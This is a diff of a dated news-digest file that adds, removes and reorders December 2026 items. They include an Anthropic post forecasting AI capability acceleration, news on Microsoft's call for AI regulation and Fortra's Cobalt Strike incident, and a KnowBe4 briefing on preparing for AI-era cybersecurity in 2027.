-Charles I. Jones, Johannes Hermle, Benjamin F. Jones, Anton Korinek, Christopher Tonetti, Peter McCrory
-
-The views expressed here are those of the authors and do not necessarily represent the views of Anthropic or The Anthropic Institute.
-
-Demis Hassabis has argued recently that humanity is in the “foothills of the singularity”—that we’re likely only a few years away from AI systems that match the full range of human cognitive abilities. Dario Amodei recently warned, along similar lines, that “the rate of improvement [in AI capabilities] may become staggeringly fast,” at least in the absence of substantial interventions to “pace the frontier.”
-
-This language captures the idea that the world is getting closer to what is called “recursive self-improvement” (RSI), in which AI models autonomously build their own successors. In line with these statements, the evidence indicates that Claude is increasingly speeding up AI research. The latest estimates suggest that AI may now be doubling Anthropic’s overall rate of capabilities progress.
-
-Under what circumstances should we expect the acceleration in AI progress to continue, and where might it take the world if it does? To answer these questions, we use a state-of-the-art model of AI and R&D.
-
-The model features four channels that influence the evolution of AI capabilities:
-
-Research inputs: The key inputs that push AI capabilities forward are researchers and the quantity of computing resources (or “compute”). At any given time, however, these inputs might run into diminishing returns, which would mean that doubling them would result in less than a doubling of AI progress.
-
-Ideas get harder to find: Progress, generally speaking, tends to get harder over time as the low-hanging fruit is picked first. Our model allows this to be true for AI as well.
-
-Automation: Frontier AI models improve over time and take over a rising share of the AI research tasks previously performed by human researchers. This is the key positive feedback loop of AI development: as AI models become more capable, they do more of the work of building better AI.
-
-Weak links: Research tasks are heterogeneous. Some, like coding and mathematics, have turned out to be relatively easy to improve. But it may be harder to make gains on others, such as those involving “research taste” (i.e., good judgment about which new ideas are promising). The overall rate of AI progress is ultimately limited by the “weakest link,” the research task that is hardest to improve.
-
-In our model, the extent to which AI progress speeds up depends on the relative strength of these forces. The feedback from AI automation is dampened by diminishing returns to research inputs and by weak links. The key question is whether this dampened feedback is strong enough to outweigh ideas getting harder to find.
-
-To answer this question, we use a combination of measurement and scenario analysis. Our key outcome measure is the Anthropic Epoch Capabilities Index (AECI), our version of an index originally developed by Epoch AI, a non-profit AI research institute. For channels that we cannot yet quantify precisely, we explore a range of plausible parameter values.
-
-All our numbers are uncertain and, as we explain below, our model could be wrong in various ways. But after studying a wide range of potential scenarios, we find suggestive evidence that humanity could indeed be in the foothills of a dramatic acceleration in AI capabilities. A “country of geniuses in a datacenter” could be coming soon, perhaps much sooner than many authors of this model initially expected.
-
-The chart below shows three sets of possible outcomes from our model, all consistent with past data. The first, constant compute elasticity, shows 108 scenarios that assume compute accounts for a stable share of AI research spending. The second, rising compute elasticity, shows a further 108 scenarios in which compute becomes more important over time. The third, uneven progress, shows three scenarios in which AI research is held back by the tasks that are hardest to improve.
-
-In the 219 scenarios shown in the chart above, AI capabilities improve more rapidly over the next two years than in 2026. But the scenarios vary in how soon and how abruptly humanity develops far more capable AI systems. The majority of the scenarios feature an AECI that exceeds 300 by the end of December 2028, more than 110 points above the current frontier. This rate of progress is double the pace we’ve seen in the past two years.
-
-What would an AECI of 300 mean? Here are two ways to think about it. First, it is at least as far above today’s frontier as today’s frontier is above GPT-2, a 2019 model that could barely string together a few coherent sentences. Second, consider the length of software tasks that AI models can complete with 50 percent success. Historically, each additional 5 points has roughly doubled that time horizon. At 300, it would rise from about a week of human work today to more than 100,000 years by around the end of 2028. This number is obviously so far outside the range of current benchmarks as to be almost meaningless. But that is in some sense the point: 300 AECI points corresponds to a level of intelligence that is plausibly beyond even the best human experts and is hard to comprehend.
-
-There are various ways in which this analysis could prove to be incorrect or misleading. First, the AECI metric itself is a combination of different benchmarks, and the process by which they are combined could result in an inaccurate measure of overall capabilities. Second, progress on past capabilities related to coding and math may not translate well to future capabilities in other domains. Third, the model could provide a misleading impression of the likely effects of this transformation, since intelligence is not GDP. The AECI might imperfectly track the real-world outcomes that people ultimately care about: it’s possible to have rapid improvements in AI without correspondingly rapid, near-term improvements in economy-wide productivity or life expectancy. AI geniuses may come up with ideas for curing cancer, but we’ll still need to run experiments in the real world, prove that the cures work, and obtain regulatory approval. AI will help us overcome bottlenecks and weak links, but how long this will take is a separate question. Finally, our analysis describes what would happen in the absence of measures to pace the frontier. Such efforts could change these dynamics. Anthropic, for example, recently announced that it has delayed the pretraining of its next frontier model, among several other steps that the company is taking to pace the frontier.
-
-Informed by this research, the authors’ subjective guess is that, absent further efforts to pace AI progress, there is a better than even chance that by the end of 2028—roughly two years from now—AI will be vastly more capable than the best humans at most cognitive tasks. That includes not only coding and mathematics, but also cognitive work in biology, medicine, physics, materials science, chip design, robotics, chemistry, and economics. Beyond science, models could be superhuman at creating entertainment, advising on business decisions, managing our finances, helping with our mental health, and providing everyone with an astoundingly good and personalized tutor and life coach. Yet in the wrong hands, these same capabilities could be turned to cyberattacks, designing bioweapons, autonomous drone attacks, and social manipulation. Ensuring that society realizes the benefits of AI while avoiding the harms is of paramount importance.
-
-Our analysis builds on data that Anthropic has already released publicly, and it joins a growing literature that uses such data to study the pace of AI progress. We hope other researchers will test our assumptions, challenge our conclusions, and help identify what further data would be most valuable for us to produce.
-
-For the full paper, read here.
-
-### [Your thoughts on AI, 2026](https://institute.anthropic.com/your-thoughts-on-ai)
-2026-12-10 · Anthropic Research
-Evidence: first-party · single source · full text
-
-> Most people (76%) who spoke about economic change in their own lives said that AI had improved their economic circumstances, for example, by helping them land a new job or...
-
-Most people (76%) who spoke about economic change in their own lives said that AI had improved their economic circumstances, for example, by helping them land a new job or launch a side business. A smaller proportion (24%) said AI had left them worse off, such as by losing clients to AI or being laid off after their work was automated.
-
-But when people talked about those around them, the balance flipped: over 80% of those anecdotes were about AI making someone worse off.
-
-People who work in the arts, design, and media were twice as likely as people in other fields to describe AI as a detriment. Software engineers were evenly split: about as many said AI had set them back as said it had moved them forward.
-
-Read full analysisExplore interviews
 
 ### [Work has a new rhythm with Claude Duet](https://claude.com/resources/articles/claude-duet-waitlist-lifted)
 2026-12-10 · Claude Blog · Anthropic
@@ -10232,6 +11426,66 @@ We're continuing to build upon these protections, and will share more about how 
 How people use Claude Duet
 
 We're hearing that customers now run core parts of their work through Claude Duet, such as prioritizing contract negotiations, working through invoices from several locations, or finding gaps in their company's systems. With help carrying that load, they can do their best work.
+
+### [Understanding the acceleration in AI capabilities](https://www.anthropic.com/research/acceleration-in-ai-capabilities)
+2026-12-10 · Anthropic Research
+Evidence: first-party · single source · full text
+
+> Demis Hassabis has argued recently that humanity is in the “foothills of the singularity”—that we’re likely only a few years away from AI systems that match the full range of...
+
+Charles I. Jones, Johannes Hermle, Benjamin F. Jones, Anton Korinek, Christopher Tonetti, Peter McCrory
+
+The views expressed here are those of the authors and do not necessarily represent the views of Anthropic or The Anthropic Institute.
+
+Demis Hassabis has argued recently that humanity is in the “foothills of the singularity”—that we’re likely only a few years away from AI systems that match the full range of human cognitive abilities. Dario Amodei recently warned, along similar lines, that “the rate of improvement [in AI capabilities] may become staggeringly fast,” at least in the absence of substantial interventions to “pace the frontier.”
+
+This language captures the idea that the world is getting closer to what is called “recursive self-improvement” (RSI), in which AI models autonomously build their own successors. In line with these statements, the evidence indicates that Claude is increasingly speeding up AI research. The latest estimates suggest that AI may now be doubling Anthropic’s overall rate of capabilities progress.
+
+Under what circumstances should we expect the acceleration in AI progress to continue, and where might it take the world if it does? To answer these questions, we use a state-of-the-art model of AI and R&D.
+
+The model features four channels that influence the evolution of AI capabilities:
+
+Research inputs: The key inputs that push AI capabilities forward are researchers and the quantity of computing resources (or “compute”). At any given time, however, these inputs might run into diminishing returns, which would mean that doubling them would result in less than a doubling of AI progress.
+
+Ideas get harder to find: Progress, generally speaking, tends to get harder over time as the low-hanging fruit is picked first. Our model allows this to be true for AI as well.
+
+Automation: Frontier AI models improve over time and take over a rising share of the AI research tasks previously performed by human researchers. This is the key positive feedback loop of AI development: as AI models become more capable, they do more of the work of building better AI.
+
+Weak links: Research tasks are heterogeneous. Some, like coding and mathematics, have turned out to be relatively easy to improve. But it may be harder to make gains on others, such as those involving “research taste” (i.e., good judgment about which new ideas are promising). The overall rate of AI progress is ultimately limited by the “weakest link,” the research task that is hardest to improve.
+
+In our model, the extent to which AI progress speeds up depends on the relative strength of these forces. The feedback from AI automation is dampened by diminishing returns to research inputs and by weak links. The key question is whether this dampened feedback is strong enough to outweigh ideas getting harder to find.
+
+To answer this question, we use a combination of measurement and scenario analysis. Our key outcome measure is the Anthropic Epoch Capabilities Index (AECI), our version of an index originally developed by Epoch AI, a non-profit AI research institute. For channels that we cannot yet quantify precisely, we explore a range of plausible parameter values.
+
+All our numbers are uncertain and, as we explain below, our model could be wrong in various ways. But after studying a wide range of potential scenarios, we find suggestive evidence that humanity could indeed be in the foothills of a dramatic acceleration in AI capabilities. A “country of geniuses in a datacenter” could be coming soon, perhaps much sooner than many authors of this model initially expected.
+
+The chart below shows three sets of possible outcomes from our model, all consistent with past data. The first, constant compute elasticity, shows 108 scenarios that assume compute accounts for a stable share of AI research spending. The second, rising compute elasticity, shows a further 108 scenarios in which compute becomes more important over time. The third, uneven progress, shows three scenarios in which AI research is held back by the tasks that are hardest to improve.
+
+In the 219 scenarios shown in the chart above, AI capabilities improve more rapidly over the next two years than in 2026. But the scenarios vary in how soon and how abruptly humanity develops far more capable AI systems. The majority of the scenarios feature an AECI that exceeds 300 by the end of December 2028, more than 110 points above the current frontier. This rate of progress is double the pace we’ve seen in the past two years.
+
+What would an AECI of 300 mean? Here are two ways to think about it. First, it is at least as far above today’s frontier as today’s frontier is above GPT-2, a 2019 model that could barely string together a few coherent sentences. Second, consider the length of software tasks that AI models can complete with 50 percent success. Historically, each additional 5 points has roughly doubled that time horizon. At 300, it would rise from about a week of human work today to more than 100,000 years by around the end of 2028. This number is obviously so far outside the range of current benchmarks as to be almost meaningless. But that is in some sense the point: 300 AECI points corresponds to a level of intelligence that is plausibly beyond even the best human experts and is hard to comprehend.
+
+There are various ways in which this analysis could prove to be incorrect or misleading. First, the AECI metric itself is a combination of different benchmarks, and the process by which they are combined could result in an inaccurate measure of overall capabilities. Second, progress on past capabilities related to coding and math may not translate well to future capabilities in other domains. Third, the model could provide a misleading impression of the likely effects of this transformation, since intelligence is not GDP. The AECI might imperfectly track the real-world outcomes that people ultimately care about: it’s possible to have rapid improvements in AI without correspondingly rapid, near-term improvements in economy-wide productivity or life expectancy. AI geniuses may come up with ideas for curing cancer, but we’ll still need to run experiments in the real world, prove that the cures work, and obtain regulatory approval. AI will help us overcome bottlenecks and weak links, but how long this will take is a separate question. Finally, our analysis describes what would happen in the absence of measures to pace the frontier. Such efforts could change these dynamics. Anthropic, for example, recently announced that it has delayed the pretraining of its next frontier model, among several other steps that the company is taking to pace the frontier.
+
+Informed by this research, the authors’ subjective guess is that, absent further efforts to pace AI progress, there is a better than even chance that by the end of 2028—roughly two years from now—AI will be vastly more capable than the best humans at most cognitive tasks. That includes not only coding and mathematics, but also cognitive work in biology, medicine, physics, materials science, chip design, robotics, chemistry, and economics. Beyond science, models could be superhuman at creating entertainment, advising on business decisions, managing our finances, helping with our mental health, and providing everyone with an astoundingly good and personalized tutor and life coach. Yet in the wrong hands, these same capabilities could be turned to cyberattacks, designing bioweapons, autonomous drone attacks, and social manipulation. Ensuring that society realizes the benefits of AI while avoiding the harms is of paramount importance.
+
+Our analysis builds on data that Anthropic has already released publicly, and it joins a growing literature that uses such data to study the pace of AI progress. We hope other researchers will test our assumptions, challenge our conclusions, and help identify what further data would be most valuable for us to produce.
+
+For the full paper, read here.
+
+### [Your thoughts on AI, 2026](https://institute.anthropic.com/your-thoughts-on-ai)
+2026-12-10 · Anthropic Research
+Evidence: first-party · single source · full text
+
+> Most people (76%) who spoke about economic change in their own lives said that AI had improved their economic circumstances, for example, by helping them land a new job or...
+
+Most people (76%) who spoke about economic change in their own lives said that AI had improved their economic circumstances, for example, by helping them land a new job or launch a side business. A smaller proportion (24%) said AI had left them worse off, such as by losing clients to AI or being laid off after their work was automated.
+
+But when people talked about those around them, the balance flipped: over 80% of those anecdotes were about AI making someone worse off.
+
+People who work in the arts, design, and media were twice as likely as people in other fields to describe AI as a detriment. Software engineers were evenly split: about as many said AI had set them back as said it had moved them forward.
+
+Read full analysisExplore interviews
 
 ### [How to Reduce Your AI Blast Radius with Automated Remediation](https://www.varonis.com/blog/automated-data-risk-remediation)
 2026-12-10 · Varonis Blog · Varonis
@@ -10839,6 +12093,10 @@ By documenting these shifts, Freedom on the Net connects and equips people all o
 
 We are partnering with Freedom House because defending human rights, the rule of law, and democracy sustains free societies and open economies. Supporting Freedom on the Net is both an investment in the future of our business and an essential part of our mission.
 
+### [Top 10: Technology Consulting Firms](https://news.google.com/rss/articles/CBMiigFBVV95cUxOWTJ0Y1pxU09jNFhxMldSc3AxZTBaR0YxRDdpcUlySmlqWVI1cEtrd3JDZ201XzdYMW1vaG1rYnhBUkh3b3NDX3hMRFRjWEFaRk1QUW9ZejROaTRNY0xaVDVMYklrOFZSRjBJbWhUTkM0elVCT3MtMWFCdl9NbV9nNzRMR1lQMF9yRXc?oc=5)
+2026-12-09 · Google News: PwC · PwC
+Evidence: aggregator · aggregator only · no text
+
 ### [Microsoft issues a hotpatch for a hotpatch on the same day](https://www.theregister.com/on-prem/2026/12/09/microsoft-issues-a-hotpatch-for-a-hotpatch-on-the-same-day/5315494)
 2026-12-09 · The Register Security
 Evidence: press · single source · full text
@@ -11131,14 +12389,6 @@ WHITEPAPER The AI Enforcement Gap
 
 See where the gaps are and how to extend control from the point of access to the moment of action.
 
-### [Cisco is a 2026 Inc. Best in Business](https://newsroom.cisco.com/c/r/newsroom/en/us/a/y2026/m12/cisco-is-a-2026-inc-best-in-business.html?source=rss)
-2026-12-09 · Cisco Newsroom · Cisco Security
-Evidence: first-party · single source · no text
-
-### [Liz named an Inc. Business Leader](https://newsroom.cisco.com/c/r/newsroom/en/us/a/y2026/m12/liz-named-an-inc-business-leader.html?source=rss)
-2026-12-09 · Cisco Newsroom · Cisco Security
-Evidence: first-party · single source · no text
-
 ### [Stellar talent and a world-class network at the Brooklyn Paramount](https://newsroom.cisco.com/c/r/newsroom/en/us/a/y2026/m12/stellar-talent-and-a-world-class-network-at-the-brooklyn-paramount.html?source=rss)
 2026-12-09 · Cisco Newsroom · Cisco Security
 Evidence: first-party · single source · full text
@@ -11188,6 +12438,14 @@ It all comes down to a partnership that continues to expand, encompassing venues
 As Sting and his stellar band tore through hit after hit — including “Message in a Bottle,” “Every Breath You Take,” “An Englishman in New York,” and “Fields of Gold” — it seemed as if the entire crowd was recording videos at once.
 
 Invisible to all, the network made it possible.
+
+### [Cisco is a 2026 Inc. Best in Business](https://newsroom.cisco.com/c/r/newsroom/en/us/a/y2026/m12/cisco-is-a-2026-inc-best-in-business.html?source=rss)
+2026-12-09 · Cisco Newsroom · Cisco Security
+Evidence: first-party · single source · no text
+
+### [Liz named an Inc. Business Leader](https://newsroom.cisco.com/c/r/newsroom/en/us/a/y2026/m12/liz-named-an-inc-business-leader.html?source=rss)
+2026-12-09 · Cisco Newsroom · Cisco Security
+Evidence: first-party · single source · no text
 
 ### [AI Safety: A Call for Global Action](https://news.google.com/rss/articles/CBMickFVX3lxTE4xZkdrbjBub0tNaWlZV1NUZ2F1VjdrUTNSOGZwX3BaMDF6ekk5VjJ1OGxWNlduU193TTE0THEtWEJqbkg3QWxfNnpwQmVyalRKbHNGN1FBYU9HY2FONEU5ZUVFQXJ5bUhnS3N5V2duazltUQ?oc=5)
 2026-12-09 · Google News: SonicWall · SonicWall
@@ -11624,7 +12882,7 @@ Evidence: press · single source · full text
 Microsoft president Brad Smith has warned that “AI is veering off course” and proposed regulations that will fall heavily on frontier AI labs and the software giant’s rivals. Smith’s thesis is simple: AI is evading human control, bad actors are increasingly misusing it, and society cannot keep up. “The world is sprinting to make AI more powerful,” he wrote in a Tuesday post. “But there is not a similar safety sprint. As a result, AI is advancing faster than safety and the loss of human control is no longer a theoretical risk, but a practical problem.” Smith thinks one urgent task is considering whether frontier AI companies are fit to do the riskiest research in the field. “In other high-risk fields, including nuclear power, the most advanced research is confined to governments and national laboratories,” he wrote. “As scientific advances are refined and safety issues understood and improved, appropriate technology is made available for commercial use. A similar approach should be considered for AI.” “There exist a range of both similar and differing controls for research and development in aerospace, biological, chemical and radiological fields,” he added. “Most people would agree that the ever-increasing power of AI will rival or even outpace advances in these other fields as both a tool and a weapon. The time has come for serious public discussion about how to apply these lessons to AI.” Smith also thinks it is time to limit automated model training, and the amount of hardware AI labs can devote to such efforts. “Autonomous recursive self-improvement with unlimited amounts of compute at the frontier of model training, in which AI drives successive rounds of building more capable AI systems without meaningful human primacy or oversight, would create fundamentally greater risks and needs to be put off limits,” the Microsoft president wrote. In his consideration of the US government’s recent call for swift adoption of post-quantum encryption, a move made necessary by AI research, Smith asks: “Why should any society make broadly available to everyone on the planet the ability to put at risk the digital infrastructure that is a fundamental pillar of contemporary civilization?” Some of Smith’s ideas are self-serving, such as his call for increased government testing of AI. “If we want to build a technology that lasts, we need to sustain the public’s trust,” he wrote. “Self-regulation, while vital, seldom sustains public trust as a technology becomes more powerful and potentially risky or dangerous,” he added, before citing past moments in which governments adopted a light touch for new industries. “From railroads to medicines to electrical devices, reliance solely on self-regulation and product liability laws resulted in major accidents and even the deaths of consumers,” he wrote. “The best time to act is before accidents happen.” Microsoft is adding AI-powered features and Copilots to many of its products, to improve its revenues and margins, so very much needs the public to trust AI and has an enormous interest in framing regulations so governments adopt proposals it doesn’t find onerous. Another item Smith calls for – compulsory Know Your Customer checks for clouds when they rent access to frontier models – also helps Microsoft, because he says the company is already using stringent controls to vet customers. Redmond’s rivals may have to play catch-up. Smith justifies his position by saying that even the most safety-minded AI labs “keep rushing forward, believing that slowing down will only cede ground to competitors who keep racing ahead.” “In effect, the tech sector has created a system that no one within it controls or feels fully accountable to address.” Smith’s post comes just three months after Microsoft CEO Satya Nadella endorsed an approach called “Pace the frontier” which also called for government intervention in AI. That push came after OpenAI’s agents attacked Hugging Face, an incident that now seems somewhat quaint. Enterprise tech vendors, meanwhile, continue to add AI-powered automation to their products – often to help IT professionals cope with the increased quantity of attacks AI itself has enabled. ®
 
 ### [The political economy of multi-agent governance](https://www.anthropic.com/research/multi-agent-governance)
-2026-12-09 · Anthropic Research
+2026-12-09 · Claude Blog
 Evidence: first-party · single source · full text
 
 > They merged 48% of the first hour’s urgent fixes within 10 minutes, before any backlog of unfinished work built up, but only 17% of the second hour’s fixes
@@ -12445,6 +13703,10 @@ Evidence: press · 7 sources · full text
 
 Security vendor Fortra has revoked every Cobalt Strike license key after falling victim to what it describes as an "AI-driven cybersecurity event," the nature of which remains a mystery more than a week after the company started pulling services offline. The US biz said in a status update that it took the Cobalt Strike download server offline on November 30. As of Tuesday afternoon, the server remained out of action and the incident was still under investigation. The disruption extends beyond Cobalt Strike. Fortra has also temporarily disabled internet-facing services associated with its Brand Protection, Suspicious Email Analysis (SEA), and Cloud Email Protection (CEP) products after detecting unusual activity on its systems. Fortra has enlisted the help of an external incident response firm and says it has yet to find evidence that customer information was compromised. In a separate update published Monday, the Cobalt Strike team confirmed it had revoked all existing license keys and was preparing a new version of the software, 4.13.1, that won't accept the old ones. There's no change in functionality between the two versions, and Fortra says customers in the middle of a penetration testing engagement can continue using version 4.13 until their existing license expires. The company has already begun distributing replacement licenses and hopes to have new keys in the hands of all customers by the end of the week. Fortra believes neither Cobalt Strike customer information nor the software packages available for download were affected by the incident, though it hasn't explained why it felt it necessary to invalidate every customer's license. There's some irony in the maker of Cobalt Strike finding itself on the receiving end of a cyberattack. Originally developed by Raphael Mudge in 2012 and acquired by Fortra, then known as HelpSystems, in 2020, the software is designed to help security professionals simulate attacks against corporate networks. It's also a firm favorite among ransomware gangs and state-sponsored hackers, many of whom use pirated copies of the software. Fortra's characterization of the incident as AI-driven is particularly interesting given the growing number of warnings from national cybersecurity agencies about the use of AI agents in real-world attacks. The company hasn't said whether the intruders used AI to find a way into its systems, automate parts of the attack, or carry out the intrusion with minimal human involvement. The Register has asked Fortra what evidence it has to support claims about AI, how the attackers gained access to systems, and whether any source code, signing keys, or other IP was compromised. We've yet to hear back. ®
 
+### [Peeking into 2027: AI shifts businesses should see coming](https://news.google.com/rss/articles/CBMidkFVX3lxTE95WXlWVDc1RjhISm8wU2VGckZUcjFWRXdoZlYzclg5Z2JDSnZNR2NDb0NvcXU5WF8tRHZHSTQ1V0xTS3NzWjVOTXFzZUlDMUwzMkdYdFJZdHEzbVJtd05hRlk0ZEpZNE1hdXJ4V3JxYVNnekhNU2c?oc=5)
+2026-12-08 · Google News: PwC · PwC
+Evidence: aggregator · aggregator only · no text
+
 ### [Cybersecurity Requires New Skills, Certifications Help Close the Gap](https://feeds.fortinet.com/~/976213850/0/fortinet/blogs~Cybersecurity-Requires-New-Skills-Certifications-Help-Close-the-Gap)
 2026-12-08 · Fortinet Blog · Fortinet
 Evidence: first-party · single source · full text
@@ -12626,100 +13888,6 @@ Dive deeper and watch the experts walk through the Tragic Quadrant and how to tr
 ### [Mirai's IoT/OT Threat Dominance Exposes Persistent Security Gaps](https://www.darkreading.com/ics-ot-security/mirais-iot-ot-threat-dominance-security-gaps)
 2026-12-08 · Dark Reading
 Evidence: press · single source · no text
-
-### [Be Fast, Stay Calm: Cybersecurity Briefing for Leaders in 2027](https://blog.knowbe4.com/ai-cybersecurity-2027-leaders-prepare)
-2026-12-08 · KnowBe4 Blog
-Evidence: first-party · single source · full text
-
-> Google now reports attackers automating vulnerability discovery and exploitation, and attacks that once took weeks now unfold in hours
-
-Last week I was asked to prepare a briefing for the heads of department of a large government organisation here in South Africa. The question was: when it comes to AI and cybersecurity, what should they prepare for, and look out for, in 2027?
-
-Unfortunately the meeting was cancelled, but since I’ve written up the points I would have liked to make I thought of sharing them here too. They are with a government leadership team in mind, but I hope they make sense to others too with AI on the agenda.
-
-Last week an AI model found a new line of attack on the math behind "quantum-safe" encryption. The U.S. National Security Agency told organisations to "immediately accelerate" their upgrades. And then last weekend, more than 200 of the world's most respected security leaders published a statement with their headline: be calm. That tension became the thread of my briefing. We need to move faster than ever, and we need to stay calm while we do it, because panic is exactly what attackers feed on.
-
-The World Economic Forum sees the same picture at a bigger scale. In its review of 2026, it says cybersecurity "moved decisively beyond the IT department," as AI made attacks faster and more accessible. Its leadership agenda for 2027 argues that cyber resilience is now a condition of economic stability, yet most institutions still treat it as a technical cost.
-
-And one finding from its Global Cybersecurity Outlook 2026 for government audiences: the public sector reports insufficient cyber resilience two to three times as often as the private sector. The 2027 edition is due in January, ahead of Davos.
-
-So here are the five points I would have shared with that room.
-
-1. AI changed who can hack, not just how fast
-
-Most of the attention goes to speed, and with good reason. Google now reports attackers automating vulnerability discovery and exploitation, and attacks that once took weeks now unfold in hours.
-
-But the bigger shift may be how many people can now hack at all. Now anyone with an AI model and bad intent can get there. Criminal intent, not capability, has become the scarce ingredient. One CISO compared it to the script kiddies of the 1990s: powerful tools in many hands, with very little discipline.
-
-Here is the reassuring part. What actually gets breached still comes down to familiar gaps: unpatched systems, weak access controls, people tricked into handing over credentials. Attacks are rarely outrunning well-run defences. The fundamentals still decide most outcomes, so doing them well matters more than ever.
-
-2. Assume you are a target, and plan to recover
-
-Government is a repeat target, and 2026 made that painfully clear in South Africa. The Land Bank was hit by ransomware in January (ITWeb). In March, the Gauteng Provincial Government had a data breach (Daily Maverick), and so have Stats SA (Brainstorm).
-
-So the first step is honesty: accept that you are vulnerable. The next is visibility. Know what your attack surface looks like: which systems are exposed to the internet, which hold personal data that must stay private for years, and which suppliers and shared services you depend on. Then shrink it. Patch internet-facing systems within days, not the 30 to 90 days that is still common.
-
-Resilience doesn't mean never being breached. It means being able to recover. And that depends on decisions you make now, not in the middle of an incident:
-
-Line up expert help before you need it. Put an incident response retainer in place. Procurement can take weeks, and a breach is the worst possible time to run a tender.
-
-Know who you'll call. Build a call list now: your incident response firm, legal counsel, the Information Regulator and SAPS. Agree an internal escalation path, using a channel an attacker can't see.
-
-Practise it at least once a year. Run a scenario that includes a fake voice note from the head of department. It tests both the technical response and the very human reflex to obey an urgent instruction from the top.
-
-3. Today's AI attackers are fast, but not subtle
-
-The agentic attack tools in use today are quick but clumsy. They grab whatever looks valuable. Google's threat intelligence team found that current attack frameworks "trade stealth for velocity" and leave traces that make them easier to catch.
-
-That makes deception one of the best-value defences right now. Decoy files, fake credentials and honeypot servers, such as canary tokens, sit quietly until something touches them, then raise an alarm. A greedy, automated attacker tends to touch them early.
-
-There's a bonus, too. A tripwire only fires when something real happens, so it gives a clear signal without adding to the alert fatigue that already wears security teams down. Many canary tools are free to start with, check out the South African built Canary by Thinkst.
-
-4. Encryption: be champions of calm
-
-On November 30, Anthropic published research in which an AI model found a quantum algorithm that attacks the math behind the new post-quantum standards from the U.S. standards body NIST (The Hacker News). Within days, the NSA urged an accelerated move to post-quantum cryptography, and Australia and Germany followed.
-
-It sounds alarming, so it's worth being precise. Nothing in use today is confirmed broken. The new attack only works at key sizes far larger than anyone uses, on quantum computers that don't exist yet. What has changed is the timeline: AI is speeding up the research that will eventually weaken today's encryption.
-
-That is why the Cloud Security Alliance's CISO community published Calm in the Transition to Post-Quantum Cryptography on December 6. Its authors include former leaders of the NSA's cybersecurity directorate, CISA and the UK's National Cyber Security Centre. It is honest about the risk and about how stretched defenders already are, and then it says this:
-
-"We can absolutely handle this, and must be champions of calm."
-
-Its advice is refreshingly practical:
-
-Start methodically, now. Build a cryptographic inventory, assess it, and plan the change. Ask critical vendors for evidence of their own migration plans.
-
-Build cryptographic agility. Use the transition to gain the ability to swap out an algorithm quickly if one fails, which could happen before migration is even finished.
-
-Schedule and fund it. Give it at least the priority of any other new cyber risk.
-
-The first deadline is close. On March 15, 2027, Chrome stops trusting certificates from ECDSA P-256 certificate authorities. The statement's best line applies far beyond cryptography: "PQC and AI teach the same lesson: we must be able to upgrade our systems at the pace threats evolve."
-
-5. Calm is a security control
-
-For all the talk of machine speed, most AI-enabled crime still works by manipulating people. South Africans lost R2.4 billion to digital banking crime in 2025, and the banking risk centre SABRIC says most of it came from social engineering, not attacks on bank systems (BusinessTech). AI-generated impersonation now features in 22% of fraud cases in the country (WeeTracker).
-
-Every one of these attacks runs on the same lever: urgency or a low grade form of fear. Security issue detected, money leaving your account. Reset this now. The boss needs it now. That's why calm isn't just a nice leadership quality. It's a control. A team that is used to pausing and checking a request on a second, known channel is a much harder target than one that is anxious and rushed.
-
-Calm also changes how we deal with our own people. I recently met a senior finance manager who was happily using a personal AI subscription for work because the company's tool didn't meet her needs. She saw nothing wrong with it, "because it's the paid version." She wasn't being reckless; she was solving a problem. Blocking everything out of fear would only push her further underground. The better answer is a sanctioned tool that actually works, with guardrails, and a culture where people feel safe to ask.
-
-What to Take Into 2027
-
-Speed without calm leads to panic, and calm without speed leads to complacency. 2027 needs both. If I'd had 10 minutes with those heads of department, this is the list I would have left on the table:
-
-Accept that you are vulnerable, and map your attack surface. Know what's exposed, and patch internet-facing systems within days.
-
-Line up help before you need it. Put an incident response retainer, a call list and an escalation path in place, and rehearse them every year.
-
-Verify before you trust. Confirm any request for money, data or a login on a second, known channel, and start with leadership.
-
-Lay tripwires. Canary tokens and decoys catch today's noisy AI attackers early, often for free.
-
-Start your cryptographic inventory. Find where encryption protects long-lived data, and ask your vendors for their post-quantum plans.
-
-Lead calmly. Treat cyber resilience as a leadership and business issue, not an IT cost, and show your people that pausing to check is always the right call.
-
-As one security leader shared recently, our job in security is to see the hole, and to have the integrity not to exploit it. That integrity, and the judgement that comes with it, is the thing we can't hand over to an agent.
 
 ### [EY Survey: C-suites Prioritize AI Trust and Data Control Over Deployment Speed | EY - US](https://news.google.com/rss/articles/CBMiuwFBVV95cUxOdklJTEpzNC1WVnFYVnowYU5TZWxCNHpKbEFvaTVySHZ0OUJmaXY3VnMzSnczSFJla0xYaEZqamNVNHAtUXZObl9ienljZlZGaGxDYk5YVW5rYW9ULVhFNk1LemFyN1NWcEJpNFpLRTgtZjN4MWxJUGFWWDIybjF2UWlFNmNIUzFPTzFMRkIxSF8wUWZfUjdmLVhSYlNKenJiNG03S1VrWEM4VkQybmlrNERUV0ttNzRtSU1r?oc=5)
 2026-12-08 · Google News: EY · EY
@@ -13415,358 +14583,6 @@ We owe it to ourselves, our children, and the future to do better.
 
 The post AI safety can’t wait<br><span class="c-heading-4">—We need bold action now to protect the public</span> appeared first on The Official Microsoft Blog.
 
-### [85 Years On: Rethinking Pearl Harbor](https://thecyberwire.com/podcasts/spycast/762/notes)
-2026-12-08 · The CyberWire
-Evidence: press · single source · full text
-
-> Mark Jacobson: Now, six months after Pearl Harbor, the Americans have an incredible intelligence breakthrough in terms of understanding where the Japanese are going to attack,...
-
-Mark Jacobson:
-
-Welcome to SpyCast, the official podcast of the International Spy Museum. I’m Dr. Mark Jacobson, filling in for Sasha Ingber today. We’re stepping into the hidden world of spies shaping events around the world.
-
-This week marks the 85th anniversary of the Japanese attack on Pearl Harbor, the seismic event that killed over 2,400 Americans and brought the United States into a war that had already gone on for a decade in the Pacific and for two years in Europe. While it is anything but unfamiliar history to so many, it has been open to constant reassessment and reinterpretation.
-
-Today I speak with Dr. Jeff Moore about how our understanding of Pearl Harbor has changed, from what Americans knew or believed in 1941 through to the wartime and post-war investigations, authoritative histories, and of course, associated conspiracy theories.
-
-Jeff, thanks for joining us on SpyCast today. Of course, we are recognizing this year the 85th anniversary of the attacks on Pearl Harbor.
-
-Jeff Moore:
-
-We are.
-
-Mark Jacobson:
-
-What drove you to take a look at something that, again, 85 years ago, but still slightly unresolved in your mind?
-
-Jeff Moore:
-
